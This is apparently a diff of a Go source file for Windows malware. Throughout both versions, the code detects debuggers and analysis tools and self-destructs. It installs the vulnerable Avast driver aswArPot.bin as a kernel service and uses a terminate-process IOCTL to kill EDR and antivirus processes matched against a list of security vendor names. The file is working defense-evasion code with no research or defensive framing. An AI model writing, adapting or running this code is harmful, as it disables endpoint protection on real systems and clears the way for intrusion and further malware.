@@ -1,6 +1,4 @@
-// antidebug_windows.go
 //go:build windows
-// +build windows
 
 package main
 
@@ -15,22 +13,12 @@ import (
 	"golang.org/x/sys/windows"
 )
 
-// EDR/AV process names to terminate
 var edrList = []string{
-	"activeconsole", "anti malware", "anti-malware", "antimalware", "anti virus", "anti-virus",
-	"antivirus", "appsense", "authtap", "avast", "avecto", "canary", "carbonblack", "carbon black",
-	"cb.exe", "ciscoamp", "cisco amp", "countercept", "countertack", "cramtray", "crssvc",
-	"crowdstrike", "csagent", "csfalcon", "csshell", "cybereason", "cyclorama", "cylance",
-	"cyoptics", "cyupdate", "cyvera", "cyserver", "cytray", "darktrace", "defendpoint", "defender",
-	"eectrl", "elastic", "endgame", "f-secure", "forcepoint", "fireeye", "groundling", "GRRservic",
-	"inspector", "ivanti", "kaspersky", "lacuna", "logrhythm", "malware", "mandiant", "mcafee",
-	"morphisec", "msascuil", "msmpeng", "nissrv", "omni", "omniagent", "osquery", "palo alto networks",
-	"pgeposervice", "pgsystemtray", "privilegeguard", "procwall", "protectorservic", "qradar",
-	"redcloak", "secureworks", "securityhealthservice", "semlaunchsv", "sentinel", "sepliveupdat",
-	"sisidsservice", "sisipsservice", "sisipsutil", "smc.exe", "smcgui", "snac64", "sophos",
-	"splunk", "srtsp", "symantec", "symcorpu", "symefasi", "sysinternal", "sysmon", "tanium",
-	"tda.exe", "tdawork", "tpython", "vectra", "wincollect", "windowssensor", "wireshark", "threat",
-	"xagt.exe", "xagtnotif.exe", "mssense",
+	"avast", "avg", "avira", "bitdefender", "carbonblack", "crowdstrike",
+	"cybereason", "cylance", "defender", "elastic", "endgame", "f-secure",
+	"fireeye", "kaspersky", "malwarebytes", "mcafee", "msmpeng", "nissrv",
+	"palo alto", "sentinel", "sophos", "symantec", "sysmon", "tanium",
+	"trend micro", "windows defender", "xagt", "mssense",
 }
 
 const (
@@ -38,206 +26,152 @@ const (
 	ioctlTerminateProcess = 0x9988c094
 )
 
-// WindowsAntiDebugCheck performs Windows-specific anti-debug checks and terminates EDR processes
-func WindowsAntiDebugCheck() {
-	windowsAntiDebugCheckImpl() // Your original anti-debug check
-
-	// Terminate EDR/AV processes
-	if err := terminateEDRProcesses(); err != nil {
-		fmt.Printf("EDR termination failed: %v\n", err)
-		// Optionally call selfDestruct() here if critical
+func windowsAntiDebugCheck() {
+	ntdll := windows.NewLazySystemDLL("ntdll.dll")
+	proc := ntdll.NewProc("NtQueryInformationProcess")
+	if proc.Find() == nil {
+		var debugPort uintptr
+		status, _, _ := proc.Call(
+			uintptr(windows.CurrentProcess()),
+			7,
+			uintptr(unsafe.Pointer(&debugPort)),
+			unsafe.Sizeof(debugPort),
+			0,
+		)
+		if status == 0 && debugPort != 0 {
+			fmt.Println("[Anti-Debug] Debug port present")
+			selfDestruct()
+		}
 	}
+
+	if isProcessRunningWin("x64dbg") || isProcessRunningWin("ida") || isProcessRunningWin("ollydbg") {
+		fmt.Println("[Anti-Debug] Analysis tool")
+		selfDestruct()
+	}
+
+	_ = terminateEDRProcesses()
 }
 
-// windowsAntiDebugCheckImpl is the Windows-specific implementation (your original code)
-func windowsAntiDebugCheckImpl() {
-	kernel32, err := windows.LoadLibrary(deobfuscateString("\x33\x24\x31\x3e\x34\x25")) // "kernel32"
+func isProcessRunningWin(name string) bool {
+	snap, err := windows.CreateToolhelp32Snapshot(windows.TH32CS_SNAPPROCESS, 0)
 	if err != nil {
-		fmt.Println("[Anti-Debug] Failed to load kernel32")
-		selfDestruct()
+		return false
 	}
-	defer windows.FreeLibrary(kernel32)
-
-	isDebuggerPresent, err := windows.GetProcAddress(kernel32, deobfuscateString("\x18\x3c\x25\x26\x31\x27\x22\x25\x27\x33\x33\x24\x31\x3e\x34\x25\x23\x32\x28\x34\x35\x31\x32")) // "IsDebuggerPresent"
-	if err != nil {
-		fmt.Println("[Anti-Debug] Failed to get IsDebuggerPresent")
-		selfDestruct()
+	defer windows.CloseHandle(snap)
+	var pe windows.ProcessEntry32
+	pe.Size = uint32(unsafe.Sizeof(pe))
+	nameLower := strings.ToLower(name)
+	if err := windows.Process32First(snap, &pe); err != nil {
+		return false
 	}
-
-	var beingDebugged uint32
-	_, _, err = windows.SyscallN(uintptr(isDebuggerPresent))
-	if err != nil && err.Error() != "The operation completed successfully." {
-		fmt.Println("[Anti-Debug] Syscall error")
-		selfDestruct()
+	for {
+		exe := utf16ToString(pe.ExeFile[:])
+		if strings.Contains(strings.ToLower(exe), nameLower) {
+			return true
+		}
+		if err := windows.Process32Next(snap, &pe); err != nil {
+			break
+		}
 	}
-	if beingDebugged != 0 {
-		fmt.Println("[Anti-Debug] Debugger detected")
-		selfDestruct()
-	}
+	return false
 }
 
 func terminateEDRProcesses() error {
-	// Find the driver file
 	driverPath := ""
-	err := filepath.Walk(".", func(path string, info os.FileInfo, err error) error {
+	_ = filepath.Walk(".", func(p string, info os.FileInfo, err error) error {
 		if err != nil {
 			return err
 		}
 		if strings.ToLower(info.Name()) == "aswarpot.bin" {
-			driverPath, _ = filepath.Abs(path)
+			driverPath, _ = filepath.Abs(p)
 			return filepath.SkipDir
 		}
 		return nil
 	})
-	if err != nil || driverPath == "" {
+	if driverPath == "" {
 		return fmt.Errorf("driver not found")
 	}
-	fmt.Printf("Driver path: %s\n", driverPath)
-
-	// Load the driver
 	if err := loadDriver(driverPath); err != nil {
-		return fmt.Errorf("failed to load driver, try running as administrator: %v", err)
+		return err
 	}
-	fmt.Println("Driver loaded successfully!")
-
-	// Open handle to driver
-	hDevice, err := windows.CreateFile(
+	h, err := windows.CreateFile(
 		windows.StringToUTF16Ptr(`\\.\aswSP_Avar`),
 		windows.GENERIC_READ|windows.GENERIC_WRITE,
-		0,
-		nil,
-		windows.OPEN_EXISTING,
-		windows.FILE_ATTRIBUTE_NORMAL,
-		0,
+		0, nil, windows.OPEN_EXISTING, windows.FILE_ATTRIBUTE_NORMAL, 0,
 	)
 	if err != nil {
-		return fmt.Errorf("failed to open handle to driver: %v", err)
+		return err
 	}
-	defer windows.CloseHandle(hDevice)
+	defer windows.CloseHandle(h)
 
-	fmt.Println("Terminating ALL EDR/XDR/AVs...")
-
-	// Check and terminate EDR processes
-	count := checkEDRProcesses(hDevice)
-	if count > 0 {
-		fmt.Printf("Terminated %d EDR/AV processes\n", count)
-	} else {
-		fmt.Println("No EDR/AV processes found")
+	snap, err := windows.CreateToolhelp32Snapshot(windows.TH32CS_SNAPPROCESS, 0)
+	if err != nil {
+		return err
 	}
-
+	defer windows.CloseHandle(snap)
+	var pe windows.ProcessEntry32
+	pe.Size = uint32(unsafe.Sizeof(pe))
+	if err := windows.Process32First(snap, &pe); err == nil {
+		for {
+			exe := strings.ToLower(utf16ToString(pe.ExeFile[:]))
+			if isInEDRList(exe) {
+				var ret uint32
+				_ = windows.DeviceIoControl(h, ioctlTerminateProcess,
+					(*byte)(unsafe.Pointer(&pe.ProcessID)), 4, nil, 0, &ret, nil)
+			}
+			if err := windows.Process32Next(snap, &pe); err != nil {
+				break
+			}
+		}
+	}
 	return nil
 }
 
-func loadDriver(driverPath string) error {
+func loadDriver(path string) error {
 	scm, err := windows.OpenSCManager(nil, nil, windows.SC_MANAGER_ALL_ACCESS)
 	if err != nil {
 		return err
 	}
 	defer windows.CloseServiceHandle(scm)
-
-	service, err := windows.OpenService(scm, windows.StringToUTF16Ptr(serviceName), windows.SERVICE_ALL_ACCESS)
+	svc, err := windows.OpenService(scm, windows.StringToUTF16Ptr(serviceName), windows.SERVICE_ALL_ACCESS)
 	if err == nil {
-		// Service exists, check if it's running
-		var status windows.SERVICE_STATUS
-		if err := windows.QueryServiceStatus(service, &status); err != nil {
-			windows.CloseServiceHandle(service)
-			return err
+		var st windows.SERVICE_STATUS
+		_ = windows.QueryServiceStatus(svc, &st)
+		if st.CurrentState == windows.SERVICE_STOPPED {
+			_ = windows.StartService(svc, nil)
 		}
-		if status.CurrentState == windows.SERVICE_STOPPED {
-			if err := windows.StartService(service, nil); err != nil {
-				windows.CloseServiceHandle(service)
-				return err
-			}
-			fmt.Println("Starting service...")
-		}
-		windows.CloseServiceHandle(service)
+		windows.CloseServiceHandle(svc)
 		return nil
 	}
-
-	// Create service if it doesn't exist
-	service, err = windows.CreateService(
-		scm,
-		windows.StringToUTF16Ptr(serviceName),
-		windows.StringToUTF16Ptr(serviceName),
-		windows.SERVICE_ALL_ACCESS,
-		windows.SERVICE_KERNEL_DRIVER,
-		windows.SERVICE_DEMAND_START,
-		windows.SERVICE_ERROR_IGNORE,
-		windows.StringToUTF16Ptr(driverPath),
+	svc, err = windows.CreateService(
+		scm, windows.StringToUTF16Ptr(serviceName), windows.StringToUTF16Ptr(serviceName),
+		windows.SERVICE_ALL_ACCESS, windows.SERVICE_KERNEL_DRIVER, windows.SERVICE_DEMAND_START,
+		windows.SERVICE_ERROR_IGNORE, windows.StringToUTF16Ptr(path),
 		nil, nil, nil, nil, nil,
 	)
 	if err != nil {
 		return err
 	}
-	defer windows.CloseServiceHandle(service)
-
-	fmt.Println("Service created successfully.")
-
-	if err := windows.StartService(service, nil); err != nil {
-		return err
-	}
-	fmt.Println("Starting service...")
-
-	return nil
-}
-
-func checkEDRProcesses(hDevice windows.Handle) int {
-	snapshot, err := windows.CreateToolhelp32Snapshot(windows.TH32CS_SNAPPROCESS, 0)
-	if err != nil {
-		return 0
-	}
-	defer windows.CloseHandle(snapshot)
-
-	var pe windows.ProcessEntry32
-	pe.Size = uint32(unsafe.Sizeof(pe))
-
-	count := 0
-	if err := windows.Process32First(snapshot, &pe); err == nil {
-		for {
-			exeName := utf16ToString(pe.ExeFile[:])
-			if isInEDRList(strings.ToLower(exeName)) {
-				var bytesReturned uint32
-				err := windows.DeviceIoControl(
-					hDevice,
-					ioctlTerminateProcess,
-					(*byte)(unsafe.Pointer(&pe.ProcessID)),
-					4,
-					nil,
-					0,
-					&bytesReturned,
-					nil,
-				)
-				if err != nil {
-					fmt.Printf("Failed to terminate %s: %v\n", exeName, err)
-				} else {
-					fmt.Printf("Terminated %s\n", exeName)
-					count++
-				}
-			}
-			if err := windows.Process32Next(snapshot, &pe); err != nil {
-				break
-			}
-		}
-	}
-	return count
-}
-
-func utf16ToString(chars []uint16) string {
-	var s []uint16
-	for _, c := range chars {
-		if c == 0 {
-			break
-		}
-		s = append(s, c)
-	}
-	return string(utf16.Decode(s))
+	defer windows.CloseServiceHandle(svc)
+	return windows.StartService(svc, nil)
 }
 
 func isInEDRList(name string) bool {
-	for _, edr := range edrList {
-		if strings.Contains(name, edr) {
+	for _, e := range edrList {
+		if strings.Contains(name, e) {
 			return true
 		}
 	}
 	return false
+}
+
+func utf16ToString(c []uint16) string {
+	var s []uint16
+	for _, v := range c {
+		if v == 0 {
+			break
+		}
+		s = append(s, v)
+	}
+	return string(utf16.Decode(s))
 }
